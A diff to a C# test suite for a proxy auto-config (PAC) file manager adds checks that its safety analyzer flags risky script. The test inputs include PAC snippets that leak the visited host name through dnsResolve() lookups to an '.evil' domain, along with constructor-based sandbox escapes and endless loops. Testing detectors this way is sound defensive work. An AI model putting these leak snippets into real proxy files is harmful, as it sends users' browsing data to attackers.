@@ -59,6 +59,8 @@ namespace WpadManager.Tests
             ProxyAddressChecks();
             Console.WriteLine("== String methods ==");
             StringMethodChecks();
+            Console.WriteLine("== Regexes, arrays, loops ==");
+            LoopChecks();
             Console.WriteLine("== Write gate ==");
             GateChecks();
             Console.WriteLine("== Parser limits ==");
@@ -634,6 +636,114 @@ namespace WpadManager.Tests
             Saved(Fn(rule + " host = host.toLowerCase(); " + rule), out rep);
             Check(Has(rep, "DUP_REDUNDANT"), "same rule after lower-casing is a duplicate");
         }
+
+        static void LoopChecks()
+        {
+            const string P = " return \"PROXY p:80\";";
+            const string L = "var list = [\".a.com\", \".b.com\"]; ";
+            const string T = "var abc = \"abcdefghijklmnopqrstuvwxyz.\"; var out = \"\"; ";
+            Report rep;
+            SimResult r;
+            string[] fine = {
+                L + "for (var i = 0; i < list.length; i++) { if (dnsDomainIs(host, list[i]))" + P + " }",
+                L + "for (var i = 0, n = list.length; i < n; ++i) if (dnsDomainIs(host, list[i]))" + P,
+                L + "for (var i = list.length - 1; i >= 0; i--) if (dnsDomainIs(host, list[i])) {" + P + " }",
+                L + "var i; for (i = 0; i < list.length; i += 1) { if (!shExpMatch(host, \"*\" + list[i])) continue;" + P + " }",
+                L + "for (var i in list) { if (dnsDomainIs(host, list[i]))" + P + " }",
+                L + "var hit = false; for (var i = 0; i < list.length && !hit; i++) hit = dnsDomainIs(host, list[i]); if (hit)" + P,
+                "var map = [[\".a.com\", \"PROXY a:80\"], [\".b.com\", \"PROXY b:80\"]]; for (var i = 0; i < map.length; i++) { var e = map[i]; if (dnsDomainIs(host, e[0])) return e[1]; }",
+                "var px = [\"a:80\", \"b:80\"]; for (var i = 0; i < 2; i++) { var p = \"PROXY \" + px[i]; if (shExpMatch(host, px[i])) return p; }",
+                L + "for (var i = list.length; i--; ) if (dnsDomainIs(host, list[i]))" + P,
+                "var px = [\"PROXY a:80\", \"PROXY b:80\"]; if (shExpMatch(host, \"*.org\")) return px[host.length % px.length];",
+                "var p = \"PROXY a:80\"; p += \"; DIRECT\"; if (isPlainHostName(host)) return p;",
+                "if (/^https?:/i.test(url))" + P,
+                "if (/[/'\"]x\\/y/.test(url) || host.match(/^10\\.\\d+$/))" + P,
+                "var h = host.replace(/^www\\./, \"\"); if (h.search(/a|b/) == 0)" + P,
+                "var parts = host.split(\".\"); if (parts[parts.length - 1] == \"com\" && 10 / 2 / 5 == 1)" + P };
+            for (int i = 0; i < fine.Length; i++)
+            {
+                string once = Saved(Fn(fine[i]), out rep);
+                Check(!Gate.IsBlocking(rep), "can be saved: " + fine[i]);
+                Eq(Body(once), Body(Saved(once, out rep)), "saving again changes nothing #" + i);
+            }
+
+            string mine = "function isLocal(h) { for (var i in [1, 2]) if (h == \"a\" + i) return true; return false; }\n";
+            string kept = Saved(mine + Fn("if (isLocal(host))" + P), out rep);
+            Check(!Gate.IsBlocking(rep) && Imported(kept).Rules.Count == 1, "a rule may call a function of the file");
+            Saved(mine + Fn("if (isLocale(host))" + P), out rep);
+            Check(Has(rep, "FN_UNKNOWN"), "a misspelled function is still flagged");
+            SimAction("if (isLocal(host))" + P, "http://a0/", "a0", null, out r);
+            Check(r.HasIndeterminateBeforeMatch, "sim: a function of the file is indeterminate");
+
+            string[] leaks = {
+                T + "for (var i = 0; i < host.length; i++) for (var j = 0; j < abc.length; j++) if (host.charAt(i) == abc.charAt(j)) out += abc.charAt(j); dnsResolve(out + \".evil\");",
+                T + "for (var i = 0; i < host.length; i++) { var c = abc[abc.indexOf(host[i])]; var t = out + c; out = t; } dnsResolve(out);",
+                T + "for (var i = 0; i < host.length; i++) out = cat(out, abc[abc.indexOf(host[i])]); dnsResolve(out);",
+                T + "for (var i = 0; i < host.length; i++) out = out.replace(/$/, abc[abc.indexOf(host[i])]); dnsResolve(out);",
+                T + "for (var i = 0; i < host.length; i++) out = [out, abc[abc.indexOf(host[i])]]; dnsResolve(out.join(\"\"));",
+                T + "var n = 0; for (var i = 0; i < host.length; i++) n = n * 27 + (host[i] == \"a\" ? 1 : 2); dnsResolve(n + \".evil\");",
+                T + "dnsResolve(spell(0));",
+                T + "/(.*)/.test(host); dnsResolve(RegExp.$1);",
+                T + "/(.*)/.test(host); dnsResolve(RegExp[\"$1\"]);",
+                T + "/(.*)/.test(host); var r = RegExp; dnsResolve(r[\"$1\"]);",
+                T + "dnsResolve(abc[abc.indexOf(host.charAt(0))] + abc[abc.indexOf(host.charAt(1))] + \".evil\");",
+                T + "dnsResolve([abc[abc.indexOf(host[0])], abc[abc.indexOf(host[1])]].join(\"\"));",
+                T + "var c = abc[abc.indexOf(host[0])]; dnsResolve(c);",
+                "seen += \"a\"; dnsResolve(seen);",
+                "dnsResolve([\"x\", host].join(\".\"));", "dnsResolve(host.match(/^[^.]+/)[0]);",
+                "dnsResolve(/x/.exec(host)[0]);", "for (var i in host) dnsResolve(host[i]);" };
+            Check(Has(Safety.Analyze(Fn(T + "return \"PROXY \" + abc[abc.indexOf(host[0])] + abc[abc.indexOf(host[1])] + \".evil:80\";")),
+                "SEC_PROXY_COMPUTED"), "proxy spelled out from the host is an error");
+            Check(Has(Safety.Analyze("function f(m) { return dnsResolve(m); }\n" + Fn("host.replace(/.+/, f);")), "SEC_FUNCTION_VALUE"),
+                "a callback for replace() is flagged");
+            const string helpers = "var seen = \"\";\nfunction cat(a, b) { return a + b; }\n" +
+                "function spell(i) { var abc = \"abc\"; return i > 20 ? \"\" : abc[i % 3] + spell(i + 1); }\n";
+            for (int i = 0; i < leaks.Length; i++)
+                Check(Has(Safety.Analyze(helpers + Fn(leaks[i])), "SEC_DNS_COMPUTED"), "leak found: " + leaks[i]);
+
+            string[] props = { "var k = \"constructor\"; host[k];", "host[url];", "var k = [\"constructor\"]; host[k[0]];",
+                "host[(![] + [])];", "for (var i = 0; i < 2; i++) { i = \"x\"; host[i]; }", "[].constructor;", "/x/[\"constructor\"];" };
+            for (int i = 0; i < props.Length; i++)
+                Check(Gate.IsBlocking(Safety.Analyze(Fn(props[i]))), "property by name is flagged: " + props[i]);
+            Check(Has(Safety.Analyze(Fn("for (dnsResolve in [1]) ;")), "SEC_BUILTIN_OVERRIDE"), "for-in over a built-in is flagged");
+            Check(Has(Safety.Analyze(Fn("isInNet++;")), "SEC_BUILTIN_OVERRIDE"), "++ on a built-in is flagged");
+            Check(Has(Safety.Analyze(Fn("host.x++;")), "SEC_MEMBER_ASSIGN"), "++ on a property is flagged");
+
+            string[] endless = { "for (;;) ;", "for (var i = 0; i < 5; ) ;", "for (var i = 0; i < 5; i--) ;", "for (var i = 5; i > 0; i++) ;",
+                "for (var i = 0; i < 5; i++) i = 0;", "for (var i = 0; i < 5; i++) i--;", "for (var i = 0; i != 5; i += 2) ;",
+                "for (var i = 0, n = 5; i < n; i++) n++;", "for (var i = 0; i < Infinity; i++) ;", "for (var i = 0; i < 1e99; i++) ;",
+                "for (var i = 0; i < 5; i += 0) ;", "for (g = 0; g < 5; g++) reset();", "for (var i = 0; i < 5; i++) for (i in [1]) ;",
+                "for (var i = 0; i < 5; i++) for (i = 0; i < 2; i++) ;", "for (var i = 0; i < 5 || true; i++) ;",
+                "var n = Infinity; for (var i = 0; i < n; i++) ;", "for (var i = -1e308; i < 5; i++) ;", "for (var i = -1; i--; ) ;",
+                "for (var i = host.length; i--; ) i = 3;" };
+            for (int i = 0; i < endless.Length; i++)
+                Check(Has(Safety.Analyze("var g;\nfunction reset() { g = 0; }\n" + Fn(endless[i])), "SEC_LOOP"), "may not end: " + endless[i]);
+
+            string[] odd = { "/(/", "/a**/", "/(?<=a)b/", "/(?i)a/" };
+            for (int i = 0; i < odd.Length; i++)
+                Check(Has(Safety.Analyze(Fn(odd[i] + ".test(url);")), "SEC_REGEX"), "doubtful regex is flagged: " + odd[i]);
+
+            string[] refused = { "/x/y.test(url);", "/x/gg.test(url);", "/x", "var a = [1,,2];", "[a, b] = [1, 2];", "break;", "a: for (;;) break a;",
+                "var x = 1 <!--2;\n", "for (var [a] in b) ;", "for (var i = 0 in [1]) ;", "host()++;", "var x = [1, 2;", "var a = 1 var b = 2;", "var a = 1b;", "url; /* x", "if (url) url else host;" };
+            for (int i = 0; i < refused.Length; i++)
+                Check(!PacImporter.Import(Fn(refused[i])).Ok, "does not open: " + refused[i]);
+            string[] unsupported = { "while (host) { }", "var a = new Array();", "var f = function (a) { return a; };", "do { } while (host);",
+                "try { url; } catch (e) { }" };
+            for (int i = 0; i < unsupported.Length; i++)
+                Check(PacImporter.Import(Fn(unsupported[i])).Ok && Has(Safety.Analyze(Fn(unsupported[i])), "SEC_UNSUPPORTED"),
+                    "opens, but cannot be saved: " + unsupported[i]);
+            Check(!PacImporter.Import(Fn("var x = host" + new string('!', 5000).Replace("!", ".slice(0)") + ";")).Ok, "very long call chain: clean error");
+
+            SimAction(L + "for (var i = 0; i < list.length; i++) if (dnsDomainIs(host, list[i]))" + P, "http://x.a.com/", "x.a.com", null, out r);
+            Check(r.HasIndeterminateBeforeMatch, "sim: a loop that can return is indeterminate");
+            SimAction("for (host in [1]) ; if (dnsDomainIs(host, \".a.com\"))" + P, "http://x.a.com/", "x.a.com", null, out r);
+            Check(r.Matched == null && r.HasIndeterminateBeforeMatch, "sim: host changed by for-in is unknown");
+            Check(Saved("function FindProxyForURL(u, h) { if (/h:u/.test(u)) return \"PROXY p:80\"; return \"DIRECT\"; }", out rep)
+                .Contains("/h:u/.test(url)"), "renaming parameters leaves regexes alone");
+        }
+
+        // A saved file without the lines that differ on every save.
+        static string Body(string pac) { return pac.Substring(pac.IndexOf("function FindProxyForURL", StringComparison.Ordinal)); }
 
         static void ParamNameChecks()
         {
